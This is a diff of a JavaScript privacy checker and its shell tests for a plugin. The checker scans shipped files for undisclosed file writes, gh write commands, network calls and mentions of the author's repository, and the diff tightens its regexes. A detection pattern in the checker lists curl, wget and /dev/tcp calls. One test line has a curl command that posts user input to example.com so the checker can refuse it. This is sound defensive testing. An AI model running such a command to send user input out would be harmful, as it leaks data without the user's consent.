@@ -123,7 +123,7 @@ const NAME_EXCEPTIONS = {
 // the exact count of calls in the file. If it changes, someone must look at PRIVACY.md again and then set
 // the new number. `row` is a text of the row that covers the calls.
 const JS = /\b(?:writeFileSync|appendFileSync|createWriteStream|mkdtempSync|mkdirSync|renameSync|copyFileSync|cpSync|openSync|writeFile|appendFile)\s*\(/g
-const PY = /\bopen\((?:[^()]*,\s*)?["'][wax]|\.write_text\(|\.write_bytes\(|\.mkdir\(|\bmkdtemp\(/g
+const PY = /\bopen\((?:(?:[^()]|\((?:[^()]|\([^()]*\))*\))*,\s*)?(?:mode\s*=\s*)?["'][wax]|\.write_text\(|\.write_bytes\(|\.mkdir\(|\bos\.makedirs\(|\bmkdtemp\(/g
 const SH = /(?<=^|[\s;}\])'"])\d?>{1,2}[ \t]*"?(?!\/dev\/null)(?:[$\/.~]|[\w-]+[.\/])|\bmktemp\b(?=[ \t]+["-]|[ \t]*(?:\)|2>|"))|\bmkdir -p\b|\btee[ \t]+[-"$\/.]|\btar[ \t]+-?c|\b(?:cp|mv)[ \t]+(?:-[\w-]*[ \t]+)*["$<\/.]/gm
 const spans = text => [...text.matchAll(/^\s*```[^\n]*\n([\s\S]*?)^\s*```/gm), ...text.replace(/^\s*```[\s\S]*?^\s*```/gm, '').matchAll(/`([^`\n]+)`/g)].map(m => m[1]).join('\n')
 const uncommented = (text, mark) => text.split('\n').filter(l => !l.trim().startsWith(mark)).join('\n')
@@ -219,6 +219,7 @@ function pv2() {
 // ---- PV3: the README link, and card.log ------------------------------------------------------------
 // Each text that names card.log must say that it is deleted, and not that it is kept, or that an older
 // version wrote it. The unit is a sentence or a table row in Markdown, and a paragraph in a script.
+// "Older version" takes only its own sentence or cell out of the unit, so the rest must still be true.
 // card.py is out: it writes the file, this repository does not change it, and gate.py deletes the file.
 // CHANGELOG.md is out: it is history.
 function pv3() {
@@ -230,9 +231,11 @@ function pv3() {
     const units = f.endsWith('.md') ? text.replace(/\n(?!\n|[|\-#])/g, ' ').split('\n').flatMap(l => (l.startsWith('|') ? [l] : l.split(/(?<=[.:!?])\s+/))) : text.split(/\n\s*\n/)
     for (const u of units.filter(u => u.includes('card.log'))) {
       seen++
-      const deleted = /delet|unlink/i.test(u) && !/\b(?:never|not|nothing) delet/i.test(u)
-      const keeps = /\bkeeps?\b|\bkept\b|until you delete/i.test(u)
-      if ((!deleted || keeps) && !/older version/i.test(u)) bad(`${f} says that this version keeps card.log: ${u.trim().slice(0, 160)}`)
+      const now = u.split(/(?<=[.!?|])\s+/).filter(s => !/older version/i.test(s)).join(' ')
+      if (!now.includes('card.log')) continue
+      const deleted = /delet|unlink/i.test(now) && !/(?:\bnever|\bnot|\bnothing|n't) delet/i.test(now)
+      const keeps = /\bkeeps?\b|\bkept\b|until you delete/i.test(now)
+      if (!deleted || keeps) bad(`${f} says that this version keeps card.log: ${u.trim().slice(0, 160)}`)
     }
   }
   if (seen < 4) bad(`only ${seen} texts name card.log`)
@@ -271,39 +274,44 @@ const PROSE = {
 const REPO = String.raw`(?:(?:-R|--repo)[ =]\S+ )?`
 const GH = new RegExp(String.raw`\bgh ${REPO}(issue|pr|label|repo|release|run|workflow|search|gist|auth|secret|variable|project) ${REPO}([a-z]+)\b`, 'g')
 const NET = /\b(?:curl|wget) +[-"'$h]|\bfetch\(|\bimport (?:urllib|http|socket|requests)\b|^\s*from (?:urllib|http|socket|requests)[\w.]* import\b|from ['"](?:node:)?(?:https?|net|dgram)['"]|\b(?:require|import)\(['"](?:node:)?(?:https?|net|dgram)['"]\)|\/dev\/tcp\//m
+// The same command as an argument array: execFileSync('gh', ['issue', 'create'])
+const GH_ARGS = /["']gh["'],\s*\[?\s*["']([a-z]+)["'],\s*["']([a-z]+)["']/g
 function sendKeys(text) {
-  const gh = [...text.matchAll(GH)]
+  const gh = [...text.matchAll(GH), ...text.matchAll(GH_ARGS)]
     .map(m => `${m[1]} ${m[2]}`).filter(v => !GH_READ.test(v) && !/^auth (?:status|failure)$/.test(v)).map(v => 'gh ' + v)
   const api = [...text.matchAll(/\bgh api\b[^\n`]*/g)].filter(m => /\s(?:-X|--method|-f|-F|--field|--raw-field|--input)\b/.test(m[0])).map(() => 'gh api write')
   // WAR has no network call of its own today, so this kind has no row in KINDS.
   const net = NET.test(text) ? ['network call'] : []
   return [...gh, ...api, ...net, ...Object.keys(PROSE).filter(k => PROSE[k].test(text))]
 }
-// Each shipped file that names the author's repository or issue #2436.
-const AUTHOR = /Ljferrer\/WorkAuditRefine|#2436\b|\bplugin(?:'s own)? repo\b|the `repository` slot/
+// Each shipped file that names the author's repository or issue #2436. The number is the exact count of
+// those names in the file, as in WRITERS. If it changes, look at PRIVACY.md again and then set the new number.
+const AUTHOR = /Ljferrer\/WorkAuditRefine|#2436\b|\bplugin(?:'s own)? repo\b|the `repository` slot/g
+const authorNames = f => (read(f).match(AUTHOR) ?? []).length
 const POSTS = { usage: 'Usage comment', review: '`/war-review` issue', seed: 'Seed-candidate issue' }
 const AUTHOR_FILES = {
-  'skills/war-strategy/references/fork-trials.md': 'usage',
-  'skills/war-room/SKILL.md': 'usage',
-  'skills/war/references/schemas.md': 'usage',
-  'skills/war-review/SKILL.md': 'review',
-  'skills/war-review/references/offer-issue.md': 'review',
-  'skills/lessons-learned/SKILL.md': 'seed',
-  'skills/lessons-learned/references/seeding.md': 'seed',
-  'skills/war/references/glossary-cold.md': 'seed',
-  'skills/war/assets/war-config.mjs': 'a comment that cites the issue',
+  'skills/war-strategy/references/fork-trials.md': [3, 'usage'],
+  'skills/war-room/SKILL.md': [1, 'usage'],
+  'skills/war/references/schemas.md': [2, 'usage'],
+  'skills/war-review/SKILL.md': [2, 'review'],
+  'skills/war-review/references/offer-issue.md': [1, 'review'],
+  'skills/lessons-learned/SKILL.md': [1, 'seed'],
+  'skills/lessons-learned/references/seeding.md': [6, 'seed'],
+  'skills/war/references/glossary-cold.md': [1, 'seed'],
+  'skills/war/assets/war-config.mjs': [1,'a comment that cites the issue'],
 }
 function pv4() {
   const rows = sends(), first = new Map(rows.map(r => [r[0], r]))
   const hits = collect(sendKeys)
   settle('send', hits, k => k in KINDS && first.has(KINDS[k]), LOCAL, 14)
   for (const k of Object.keys(KINDS)) if (!hits.has(k) && !k.startsWith('gh ')) bad(`the scan finds no ${k}`)
-  for (const f of shipped.filter(f => AUTHOR.test(read(f)))) {
-    const by = AUTHOR_FILES[f]
-    if (!by) bad(`no PRIVACY.md row for the author's repository in ${f}`)
-    else if (by in POSTS && !first.has(POSTS[by])) bad(`no row "${POSTS[by]}" for ${f}`)
+  for (const f of shipped.filter(authorNames)) {
+    const [known, by] = AUTHOR_FILES[f] ?? [], count = authorNames(f)
+    if (!by) { bad(`no PRIVACY.md row for the author's repository in ${f}`); continue }
+    if (count !== known) bad(`${f} names the author's repository ${count} times, and ${known} are known`)
+    if (by in POSTS && !first.has(POSTS[by])) bad(`no row "${POSTS[by]}" for ${f}`)
   }
-  for (const f of Object.keys(AUTHOR_FILES)) if (!shipped.includes(f) || !AUTHOR.test(read(f))) bad(`${f} does not name the author's repository`)
+  for (const f of Object.keys(AUTHOR_FILES)) if (!shipped.includes(f) || !authorNames(f)) bad(`${f} does not name the author's repository`)
   for (const name of Object.values(POSTS)) {
     const text = (first.get(name) ?? []).join(' ')
     if (!/after your yes/.test(text) || !/public/i.test(text) || !/GitHub name/.test(text)) bad(`the row "${name}" does not say: after your yes, public, your GitHub name`)
@@ -339,6 +347,14 @@ say agents/war-worker.md 'Put each prompt in `prompts.log`.'
 red 'PV1: a new store file in agent text is refused' pv1 'store name: prompts.log'
 say hooks/reply-standard/gate.py '(HERE / "x").open("a", encoding="utf-8")'
 red 'PV1: a new write call in Python is refused' pv1 'write call in hooks/reply-standard/gate.py'
+say hooks/reply-standard/gate.py 'os.makedirs(folder)'
+red 'PV1: a new folder call in Python is refused' pv1 'write call in hooks/reply-standard/gate.py'
+say hooks/reply-standard/gate.py 'f = open(os.path.join(home, name), "a")'
+red 'PV1: a Python open with a call in its path is refused' pv1 'write call in hooks/reply-standard/gate.py'
+say hooks/reply-standard/gate.py 'f = open(name, mode="w")'
+red 'PV1: a Python open with a named mode is refused' pv1 'write call in hooks/reply-standard/gate.py'
+say hooks/reply-standard/gate.py 'f = (HERE / "x").open(mode="w")'
+red 'PV1: a pathlib open with a named mode is refused' pv1 'write call in hooks/reply-standard/gate.py'
 say hooks/vale-md/vale-md.sh 'printf "%s\n" "$input" >> "$HOME/typed"'
 red 'PV1: a new write call in a shell script is refused' pv1 'write call in hooks/vale-md/vale-md.sh'
 say skills/war/assets/land-decision.mjs "fs.appendFileSync(path.join(home, 'x'), row)"
@@ -399,6 +415,8 @@ say README.md '`card.log` stays until you delete it.'
 red 'PV3: a README that says it stays until you delete it is refused' pv3 'README.md says that this version keeps card.log'
 say skills/war-room/SKILL.md 'The start of each prompt goes to `card.log`.'
 red 'PV3: skill text that says it is refused' pv3 'skills/war-room/SKILL.md says that this version keeps card.log'
+mutant; edit PRIVACY.md 'This version deletes it at once, after each prompt' 'Nothing deletes it'
+red 'PV3: a card.log row that says nothing deletes it is refused' pv3 'PRIVACY.md says that this version keeps card.log'
 
 say skills/war/SKILL.md 'Run `gh gist create report.md`.'
 red 'PV4: a new gh write is refused' pv4 'send: gh gist create'
@@ -406,6 +424,10 @@ say agents/war-refiner.md 'Run `gh api repos/o/r/issues -f title=x`.'
 red 'PV4: a write with gh api is refused' pv4 'send: gh api write'
 say skills/aftermath/SKILL.md 'Post the totals on #2436.'
 red "PV4: a new post to the author is refused" pv4 "author's repository in skills/aftermath/SKILL.md"
+say skills/war-review/SKILL.md 'Run `gh issue create -R Ljferrer/WorkAuditRefine`.'
+red 'PV4: a second post to the author from a listed file is refused' pv4 "skills/war-review/SKILL.md names the author's repository 3 times, and 2 are known"
+say skills/war/assets/land-decision.mjs "execFileSync('gh', ['gist', 'create', f])"
+red 'PV4: a gh write with an argument array is refused' pv4 'send: gh gist create'
 say hooks/vale-md/vale-md.sh 'curl -d "$input" https://example.com'
 red 'PV4: a direct network call is refused' pv4 'send: network call'
 mutant; edit PRIVACY.md '| Seed-candidate issue |' '| A lesson |'
